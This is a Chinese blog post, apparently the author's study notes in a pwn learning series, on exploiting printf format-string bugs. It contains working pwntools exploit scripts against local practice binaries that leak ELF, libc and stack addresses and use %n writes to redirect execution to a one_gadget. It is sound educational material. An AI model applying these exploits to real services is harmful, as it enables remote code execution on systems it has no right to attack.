@@ -1,0 +1,412 @@
+<!DOCTYPE html>
+<html lang="zh-cn">
+  <head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  
+  <title>格式化字符串 · GuQing&#39;s Blog</title>
+  <meta name="description" content="欢迎来到我的Blog，嘿嘿😄">
+  
+  <link rel="shortcut icon" href="/favicon.png">
+  
+
+  <link rel="stylesheet" href="/vendor/bootstrap-icons/bootstrap-icons.min.css">
+  <link rel="stylesheet" href="/css/paper.css">
+  
+  <link rel="stylesheet" href="/css/post.css">
+  
+  
+  
+
+  <script type="speculationrules">
+    {
+      "prefetch": [
+        {
+          "where": {
+            "and": [
+              { "href_matches": "/*" },
+              { "not": { "href_matches": "/search/*" } },
+              { "not": { "selector_matches": "[target=_blank], [download]" } }
+            ]
+          },
+          "eagerness": "moderate"
+        }
+      ]
+    }
+  </script>
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body data-color-scheme="auto" data-config-root="/" data-toc="true" data-toc-max-depth="6" data-code-max-lines="20">
+    <script>
+      (function () {
+        var s = localStorage.getItem('color-scheme') || document.body.dataset.colorScheme || 'auto';
+        document.body.dataset.colorScheme = s;
+      })();
+    </script>
+    <a href="#main-content" id="skip-to-content">跳至主要内容</a>
+    
+<header class="site-header" id="site-header">
+  <div class="site-header-inner">
+    <a class="site-brand" href="/">
+      <img class="site-brand-avatar" src="/avatar.jpg" alt width="26" height="26" loading="eager" decoding="async">
+      <span>GuQing&#39;s Blog</span>
+    </a>
+
+    <nav class="site-nav" id="site-nav" aria-label="主导航">
+      
+      
+      <a class="site-nav-link" href="/">首页</a>
+      
+      
+      <a class="site-nav-link" href="/archives">归档</a>
+      
+      
+      <a class="site-nav-link" href="/tree">关系树</a>
+      
+      
+      <a class="site-nav-link" href="/categories">分类</a>
+      
+      
+      <a class="site-nav-link" href="/tags">标签</a>
+      
+      
+      <a class="site-nav-link" href="/friends">友链</a>
+      
+      
+      <a class="site-nav-link" href="/About-Me">关于</a>
+      
+    </nav>
+
+    <div class="site-actions">
+      
+      <button type="button" class="icon-btn search-trigger" data-search-modal-trigger aria-label="搜索文章 (Ctrl+K)" title="搜索文章 (Ctrl+K)">
+        <i class="bi bi-search" aria-hidden="true"></i>
+        <kbd>⌘K</kbd>
+      </button>
+      
+
+      <button type="button" class="icon-btn" id="theme-scheme-btn" aria-label="切换明暗主题" title="切换浅色 / 深色 / 跟随系统">
+        <i class="bi bi-circle-half" id="theme-scheme-icon" aria-hidden="true"></i>
+      </button>
+
+      <button type="button" class="icon-btn nav-menu-btn" id="nav-menu-btn" aria-label="展开导航菜单" aria-expanded="false" aria-controls="site-nav">
+        <i class="bi bi-list" aria-hidden="true"></i>
+      </button>
+    </div>
+  </div>
+</header>
+
+
+    <main id="main-content" tabindex="-1" data-pagefind-body>
+      
+
+<article class="post-article post">
+  
+
+  <header class="post-header">
+    <h1 class="post-title" data-pagefind-meta="title">格式化字符串</h1>
+
+    <div class="post-meta-row">
+      
+      <span class="post-meta-item">
+        <i class="bi bi-calendar3" aria-hidden="true"></i>
+        <time datetime="2026-12-13T00:00:00+08:00">2026-12-13</time>
+      </span>
+      
+
+      
+      <span class="post-meta-item" title="正文字数与预计阅读时长">
+        <i class="bi bi-clock" aria-hidden="true"></i>
+        <span>2.2k 字 · 约 6 分钟</span>
+      </span>
+      
+
+      
+      <span class="post-meta-item">
+        <i class="bi bi-folder2-open" aria-hidden="true"></i>
+        
+        <a href="/categories/Notes/">Notes</a>
+        
+      </span>
+      
+
+      
+      <span class="post-meta-tags">
+        
+        <a href="/tags/Linux-pwn-%E6%8E%A2%E7%B4%A2%E7%AF%87/">#Linux_pwn_探索篇</a>
+        
+      </span>
+      
+    </div>
+  </header>
+
+  
+  <details class="post-series-box" data-pagefind-ignore>
+    <summary class="post-series-summary">
+      <span class="post-series-info">
+        <i class="bi bi-collection" aria-hidden="true"></i>
+        <span>专栏：Linux · pwn · 探索篇</span>
+        <span class="post-series-badge">第 5 / 7 节</span>
+      </span>
+      <i class="bi bi-chevron-down post-series-chevron" aria-hidden="true"></i>
+    </summary>
+    <ol class="post-series-chapters">
+      
+      
+      <li>
+        <a href="/2026/11/19/%E7%A8%8B%E5%BA%8F%E7%9A%84%E7%BC%96%E8%AF%91%E3%80%81%E9%93%BE%E6%8E%A5%E3%80%81%E8%A3%85%E8%BD%BD/" class>
+          <span class="post-series-idx">01</span>
+          <span>程序的编译、链接、装载</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/11/19/ELF%E6%96%87%E4%BB%B6/" class>
+          <span class="post-series-idx">02</span>
+          <span>ELF文件</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/11/21/%E5%85%B1%E4%BA%AB%E5%BA%93/" class>
+          <span class="post-series-idx">03</span>
+          <span>共享库</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/11/25/TLS%E7%BB%93%E6%9E%84%E4%BD%93/" class>
+          <span class="post-series-idx">04</span>
+          <span>TLS结构体</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/12/13/%E6%A0%BC%E5%BC%8F%E5%8C%96%E5%AD%97%E7%AC%A6%E4%B8%B2/" class="is-current">
+          <span class="post-series-idx">05</span>
+          <span>格式化字符串</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/12/17/%E6%A0%88%E4%B8%8A%E9%80%BB%E8%BE%91%E6%BC%8F%E6%B4%9E/" class>
+          <span class="post-series-idx">06</span>
+          <span>栈上逻辑漏洞</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/12/18/ret2text/" class>
+          <span class="post-series-idx">07</span>
+          <span>ret2text</span>
+        </a>
+      </li>
+      
+    </ol>
+  </details>
+  
+
+  <div class="post-content content">
+    <h1 id="格式化字符串泄露内存"><a href="#格式化字符串泄露内存" class="headerlink" title="格式化字符串泄露内存"></a>格式化字符串泄露内存</h1><p>获取栈中被视为第 <code>n+1</code> 个参数的值：<code>%n$x</code> （<code>%n$p</code> ）<br><strong>注意：</strong><code>%x</code> <strong>其实只是</strong> <code>%d</code> <strong>的 16 进制输出，对应的是 32 位也就是 4 字节；在 64 位操作系统下，只会截取后 32 位；</strong><code>%p</code> <strong>和系统位数关联没有问题，因此建议用</strong> <code>%p</code> **。</p>
+<p>获取栈中被视为第 <code>n+1</code> 个参数对应地址的内容：<code>%n$s</code></p>
+<p>获取地址 <code>addr</code> 对应的值（<code>addr</code> 为第 <code>k</code> 个参数）：<code>addr%k$s</code></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&quot;./q&quot;</span>)</span><br><span class="line"></span><br><span class="line">libc = ELF(<span class="string">&quot;/usr/lib/x86_64-linux-gnu/libc.so.6&quot;</span>)</span><br><span class="line"></span><br><span class="line">context.arch=elf.arch</span><br><span class="line"></span><br><span class="line">context.os=elf.os</span><br><span class="line"></span><br><span class="line">context.log_level = <span class="string">&#x27;debug&#x27;</span></span><br><span class="line"></span><br><span class="line">p = process(<span class="string">&quot;./q&quot;</span>)</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;%p%41$p&quot;</span>)</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">elf.address = <span class="built_in">int</span>(p.recv(<span class="number">14</span>),<span class="number">16</span>) - <span class="number">0x2012</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;elf base: &quot;</span> + <span class="built_in">hex</span>(elf.address))</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">gdb.attach(p,<span class="string">&quot;b *$rebase(0x13a5)\nc&quot;</span>)</span><br><span class="line"></span><br><span class="line">pause()</span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">b&quot;%7$saaaa&quot;</span> + p64(elf.got[<span class="string">&#x27;puts&#x27;</span>]))</span><br><span class="line"></span><br><span class="line">libc.address = u64(p.recvuntil(<span class="string">&quot;aaaa&quot;</span>)[:-<span class="number">4</span>].ljust(<span class="number">8</span>,<span class="string">b&quot;\x00&quot;</span>)) - libc.sym[<span class="string">&#x27;puts&#x27;</span>]</span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;libc address: &quot;</span> + <span class="built_in">hex</span>(libc.address))</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.interactive()</span><br></pre></td></tr></table></figure>
+
+<p>先看一下获取elf base和libc base部分<br><img src="/Images/202612131430.png" alt="截图 202612131430" loading="lazy" decoding="async" width="638" height="303"><br>断点打在了call printf函数<br>此时的寄存器为<br><img src="/Images/202612131433.png" alt="截图 202612131433" loading="lazy" decoding="async" width="922" height="335"><br>栈空间是这样的<br><img src="/Images/202612131433-1.png" alt="202612131433 1" loading="lazy" decoding="async" width="1098" height="516"><br>可以看到23是一个libc，算一下，0x23 + 1 + 5 &#x3D; 41<br><img src="/Images/202612131459.png" alt="截图 202612131459" loading="lazy" decoding="async" width="873" height="512"><br>根据起始地址然后算一下就行了<br>为什么脚本不写成下面这样呢</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,p64(elf.got[<span class="string">&#x27;puts&#x27;</span>])) + <span class="string">b&quot;%6$&quot;</span></span><br></pre></td></tr></table></figure>
+<p><img src="/Images/202612131755.png" alt="截图 202612131755" loading="lazy" decoding="async" width="912" height="245"><br>会发现发送的8字节地址有两个00，也就是地址是0x000064915d8d9fa8<br>00也就是<code>\0</code>，会被阶段，导致后面的%6$并没有被传入</p>
+<h1 id="格式化字符串覆盖内存"><a href="#格式化字符串覆盖内存" class="headerlink" title="格式化字符串覆盖内存"></a>格式化字符串覆盖内存</h1><p>原理视频讲的不是很明白<br>一句话概括核心原理：</p>
+<blockquote>
+<p><code>printf</code> 里有一个特殊的占位符 <strong><code>%n</code></strong>，它不是用来“打印”的，而是用来<strong>把到目前为止已经输出的字符总数，写入到对应参数所指向的内存地址中</strong>。</p>
+</blockquote>
+<p><strong>三个核心拼图</strong><br><strong>1. 怎么“写”？—— <code>%n</code> 家族</strong></p>
+<ul>
+<li><strong><code>%n</code></strong>：往目标地址写入 <strong>4 字节</strong>（<code>int</code>）</li>
+<li><strong><code>%hn</code></strong>：往目标地址写入 <strong>2 字节</strong>（<code>short</code>）</li>
+<li><strong><code>%hhn</code></strong>：往目标地址写入 <strong>1 字节</strong>（<code>char</code>，<strong>64 位最常用</strong>，一次最多只需输出 255 个字符）<br><strong>2. 怎么控制“写什么值”？—— <code>%&lt;数字&gt;c</code></strong></li>
+<li><code>%n</code> 写入的数字 &#x3D; <strong>遇到它之前总共输出的字符个数</strong>。</li>
+<li>比如想写入 <code>0x12</code>（十进制 18），就在前面写 <code>%18c</code>（输出 18 个字符宽度的内容），此时计数器就是 18，紧接着的 <code>%hhn</code> 就会把 <code>0x12</code> 写进去。<br><strong>3. 怎么控制“写到哪个地址”？—— <code>%&lt;k&gt;$n</code> + 在栈上放目标地址</strong></li>
+<li><strong><code>%k$hhn</code></strong> 表示：直接取 <code>printf</code> 的<strong>第 <code>k</code> 个参数</strong>当作内存地址，往里面写 1 字节。</li>
+<li>因为你的输入 <code>buf</code> 本身就在栈上，你只要把<strong>目标地址</strong>（如 <code>0x404050</code>）塞进 <code>buf</code> 里，再数清楚它在第几个参数位置（假设是第 8 个），用 <code>%8$hhn</code> 就能精准往 <code>0x404050</code> 写值。</li>
+</ul>
+<p><strong>举个具体例子（64 位）</strong><br>假设你的输入 <code>buf</code> 在栈上从<strong>第 6 个参数</strong>开始，你想往地址 <code>0x404050</code> 写入 <strong><code>0x12</code></strong>（十进制 18）：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">payload = <span class="string">b&quot;%18c%8$hhn&quot;</span> + <span class="string">b&quot;AAAAAA&quot;</span> + p64(<span class="number">0x404050</span>)</span><br></pre></td></tr></table></figure>
+<p>执行过程拆解（每 8 字节对应 1 个栈参数）：</p>
+<ul>
+<li><strong>第 6 个参数（0~7 字节）</strong>：<code>b&quot;%18c%8$h&quot;</code></li>
+<li><strong>第 7 个参数（8~15 字节）</strong>：<code>b&quot;hnAAAAAA&quot;</code>（<code>AAAAAA</code> 用来凑齐 16 字节对齐）</li>
+<li><strong>第 8 个参数（16~23 字节）</strong>：<code>p64(0x404050)</code>（目标地址）<br>当 <code>printf(payload)</code> 运行时：</li>
+</ul>
+<ol>
+<li>读到 <code>%18c</code> → 输出 18 个字符（计数器 &#x3D; <code>18</code> &#x3D; <code>0x12</code>）。</li>
+<li>读到 <code>%8$hhn</code> → 去取第 8 个参数，拿到 <code>0x404050</code>，把当前计数器低 1 字节 <strong><code>0x12</code></strong> 写进 <code>0x404050</code>！</li>
+<li>读到 <code>AAAAAA</code> → 普通字符原样输出。</li>
+<li>遇到地址里的 <code>\x00</code> → <code>printf</code> 结束。</li>
+</ol>
+<h2 id="用pwntools生成payload"><a href="#用pwntools生成payload" class="headerlink" title="用pwntools生成payload"></a>用pwntools生成payload</h2><p>这里因为我Ubuntu版本太高，跟原视频不一样，所以复现不了提权了，只能写个小脚本练习一下了</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&quot;./q&quot;</span>)</span><br><span class="line"></span><br><span class="line">libc = ELF(<span class="string">&quot;/usr/lib/x86_64-linux-gnu/libc.so.6&quot;</span>)</span><br><span class="line"></span><br><span class="line">context.arch=elf.arch</span><br><span class="line"></span><br><span class="line">context.os=elf.os</span><br><span class="line"></span><br><span class="line">context.terminal = [<span class="string">&#x27;tmux&#x27;</span>,<span class="string">&#x27;splitw&#x27;</span>,<span class="string">&#x27;-h&#x27;</span>]</span><br><span class="line"></span><br><span class="line">context.log_level = <span class="string">&#x27;debug&#x27;</span></span><br><span class="line"></span><br><span class="line">p = process(<span class="string">&quot;./q&quot;</span>)</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;%p%5$p&quot;</span>)</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">elf.address = <span class="built_in">int</span>(p.recv(<span class="number">14</span>),<span class="number">16</span>) - <span class="number">0x2012</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;elf base: &quot;</span> + <span class="built_in">hex</span>(elf.address))</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">b&quot;%7$saaaa&quot;</span> + p64(elf.got[<span class="string">&#x27;puts&#x27;</span>]))</span><br><span class="line"></span><br><span class="line">libc.address = u64(p.recvuntil(<span class="string">&quot;aaaa&quot;</span>)[:-<span class="number">4</span>].ljust(<span class="number">8</span>,<span class="string">b&quot;\x00&quot;</span>)) - libc.sym[<span class="string">&#x27;puts&#x27;</span>]</span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;libc address: &quot;</span> + <span class="built_in">hex</span>(libc.address))</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">gdb.attach(p,<span class="string">&quot;b *$rebase(0x13a5)\nc&quot;</span>)</span><br><span class="line"></span><br><span class="line">pause()</span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,fmtstr_payload(<span class="number">6</span>,&#123;(libc.address + <span class="number">0x205000</span>):<span class="string">b&quot;hello&quot;</span>&#125;))</span><br><span class="line"></span><br><span class="line">p.interactive()</span><br></pre></td></tr></table></figure>
+
+<p><img src="/Images/202612141925.png" alt="截图 202612141925" loading="lazy" decoding="async" width="785" height="545"><br>我选取了一块libc的可写区域进行实验<br><img src="/Images/202612141928.png" alt="截图 202612141928" loading="lazy" decoding="async" width="545" height="127"><br>可以看到成功了</p>
+<h2 id="手写payload"><a href="#手写payload" class="headerlink" title="手写payload"></a>手写payload</h2><h3 id="覆盖小数字"><a href="#覆盖小数字" class="headerlink" title="覆盖小数字"></a>覆盖小数字</h3><p>对于小于机器字长的数字，如果把地址放在格式化字符串前面会使得已输出字符个数大于数字大小，因此要将地址放在后面。以数字2为例： <code>aa%k$n[padding][addr] </code><br>64 位下机器字长是 <strong>8 字节</strong>，而且 64 位地址高位自带 <code>\x00\x00</code>（放前面会直接截断 <code>printf</code>），所以 <strong>64 位不管写大数字还是小数字，地址一律都要放在后面</strong>（也就是永远用这种 <code>[格式化字符串][padding][addr]</code> 的结构）。</p>
+<h3 id="覆盖大数字"><a href="#覆盖大数字" class="headerlink" title="覆盖大数字"></a>覆盖大数字</h3><p>直接一次性输出大数字个字节来进行覆盖时间过长，因此需要把大数字拆分成若干个部分，分别进行覆盖。比如<code>hhn</code> 按字节写或<code>hn</code> 按双字写。以<code>hhn</code> 写入32bit数为例，payload形式为：<code>[addr][addr+1][addr+2][addr+3]``[pad1]%k$hhn[pad2]%(k+1)$hhn[pad3]%(k+2)$hhn[pad4]%(k+3)$hhn</code></p>
+<p>既然复现不了脚本，就解读一下</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">payload = <span class="string">&#x27;&#x27;</span> payload += <span class="string">&#x27;%&#123;&#125;c%&#123;&#125;$hhn&#x27;</span>.<span class="built_in">format</span>(one_gadget &gt;&gt; <span class="number">0</span> &amp; <span class="number">0xFF</span>, <span class="number">11</span>) </span><br><span class="line">payload += <span class="string">&#x27;%&#123;&#125;c%&#123;&#125;$hhn&#x27;</span>.<span class="built_in">format</span>(((one_gadget &gt;&gt; <span class="number">8</span> &amp; <span class="number">0xFF</span>) - (one_gadget &gt;&gt; <span class="number">0</span> &amp; <span class="number">0xFF</span>) + <span class="number">0x100</span>) &amp; <span class="number">0xFF</span>, <span class="number">12</span>) </span><br><span class="line">payload += <span class="string">&#x27;%&#123;&#125;c%&#123;&#125;$hhn&#x27;</span>.<span class="built_in">format</span>(((one_gadget &gt;&gt; <span class="number">16</span> &amp; <span class="number">0xFF</span>) - (one_gadget &gt;&gt; <span class="number">8</span> &amp; <span class="number">0xFF</span>) + <span class="number">0x100</span>) &amp; <span class="number">0xFF</span>, <span class="number">13</span>) </span><br><span class="line">payload = payload.ljust((<span class="built_in">len</span>(payload) + <span class="number">7</span>) // <span class="number">8</span> * <span class="number">8</span>) </span><br><span class="line">payload += p64(exit_hook) </span><br><span class="line">payload += p64(exit_hook + <span class="number">1</span>) </span><br><span class="line">payload += p64(exit_hook + <span class="number">2</span>)</span><br></pre></td></tr></table></figure>
+<ul>
+<li>这个payload写的很巧妙，one_gadet的地址像<code>0xe3afe</code>这样的不到三字节</li>
+<li>它拆成了三个字节，参数位置就不用说了，具体看调试</li>
+<li><code>one_gadget &gt;&gt; 0 &amp; 0xFF</code>这个很好理解，实际上就是获取最低位的字节嘛，也就是0xfe</li>
+<li><code>((one_gadget &gt;&gt; 8 &amp; 0xFF) - (one_gadget &gt;&gt; 0 &amp; 0xFF) + 0x100) &amp; 0xFF</code>这个实际上就是计算要输出多少，因为0-255循环嘛，如果是第二个字节比第一个大，那么0x100也就没有作用了，如果是比第一个字节小，那么0x100就是让它变成整数，然后记录hhn的那个计数器也是0-255循环，来输出相应想要的数值</li>
+<li><code>((one_gadget &gt;&gt; 16 &amp; 0xFF) - (one_gadget &gt;&gt; 8 &amp; 0xFF) + 0x100) &amp; 0xFF</code>同理</li>
+</ul>
+<h1 id="非栈上格式化字符串"><a href="#非栈上格式化字符串" class="headerlink" title="非栈上格式化字符串"></a>非栈上格式化字符串</h1><p>哎，想了想，还是patchelf换一下libc吧，不然后面示例也复现不出来</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&quot;./test&quot;</span>)</span><br><span class="line"></span><br><span class="line">libc = ELF(<span class="string">&quot;/home/baiguqing/Desktop/glibc-all-in-one/libs/2.31-0ubuntu9_amd64/libc.so.6&quot;</span>)</span><br><span class="line"></span><br><span class="line">context.arch=elf.arch</span><br><span class="line"></span><br><span class="line">context.os=elf.os</span><br><span class="line"></span><br><span class="line">context.terminal = [<span class="string">&#x27;tmux&#x27;</span>,<span class="string">&#x27;splitw&#x27;</span>,<span class="string">&#x27;-h&#x27;</span>]</span><br><span class="line"></span><br><span class="line">context.log_level = <span class="string">&#x27;debug&#x27;</span></span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p = process(<span class="string">&quot;./test&quot;</span>)</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;%p%5$p%7$p%9$p&quot;</span>)</span><br><span class="line"></span><br><span class="line">elf.address = <span class="built_in">int</span>(p.recv(<span class="number">14</span>),<span class="number">16</span>) - <span class="number">0x2012</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;elf base: &quot;</span> + <span class="built_in">hex</span>(elf.address))</span><br><span class="line"></span><br><span class="line">ld_address = <span class="built_in">int</span>(p.recv(<span class="number">14</span>),<span class="number">16</span>) - <span class="number">0x11d50</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;ld base: &quot;</span> + <span class="built_in">hex</span>(ld_address))</span><br><span class="line"></span><br><span class="line">libc.address = <span class="built_in">int</span>(p.recv(<span class="number">14</span>),<span class="number">16</span>) - <span class="number">0x270b3</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;libc address: &quot;</span> + <span class="built_in">hex</span>(libc.address))</span><br><span class="line"></span><br><span class="line">stack_address = <span class="built_in">int</span>(p.recv(<span class="number">14</span>),<span class="number">16</span>) - <span class="number">0xf8</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;stack address: &quot;</span> + <span class="built_in">hex</span>(stack_address))</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">one_gadget = libc.address + [<span class="number">0xe6aee</span>,<span class="number">0xe6af1</span>,<span class="number">0xe6af4</span>][<span class="number">1</span>]</span><br><span class="line"></span><br><span class="line">exit_hook = ld_address + <span class="number">0x2ef70</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;one_gadget: &quot;</span> + <span class="built_in">hex</span>(one_gadget))</span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;exit_hook: &quot;</span> + <span class="built_in">hex</span>(exit_hook))</span><br><span class="line"></span><br><span class="line">gdb.attach(p,<span class="string">&quot;b *$rebase(0x123e)\nc&quot;</span>)</span><br><span class="line"></span><br><span class="line">pause()</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">arbitrary_offset_write</span>(<span class="params">offset, value</span>):</span><br><span class="line"></span><br><span class="line">    <span class="keyword">assert</span> <span class="number">1</span> &lt;= (stack_address + offset) &amp; <span class="number">0xffff</span> &lt; <span class="number">0x10000</span> <span class="keyword">and</span> <span class="number">1</span> &lt;= value&lt; <span class="number">0x10000</span></span><br><span class="line"></span><br><span class="line">    info(<span class="string">&quot;arbitrary_offset_write: &quot;</span> + <span class="built_in">hex</span>(offset) + <span class="string">&quot; -&gt; &quot;</span> + <span class="built_in">hex</span>(value))</span><br><span class="line"></span><br><span class="line">    p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;%&#123;&#125;c%9$hn&quot;</span>.<span class="built_in">format</span>((stack_address + offset) &amp; <span class="number">0xffff</span>))</span><br><span class="line"></span><br><span class="line">    p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;%&#123;&#125;c%37$hn&quot;</span>.<span class="built_in">format</span>(value))</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">arbitrary_offset_write(<span class="number">8</span>, one_gadget &amp; <span class="number">0xffff</span>)</span><br><span class="line"></span><br><span class="line">arbitrary_offset_write(<span class="number">8</span> + <span class="number">2</span>, one_gadget &gt;&gt; <span class="number">16</span> &amp; <span class="number">0xffff</span>)</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;exit\x00&quot;</span>)</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.interactive()</span><br></pre></td></tr></table></figure>
+<ul>
+<li>成功复现<strong>栈上相对地址写原语</strong></li>
+</ul>
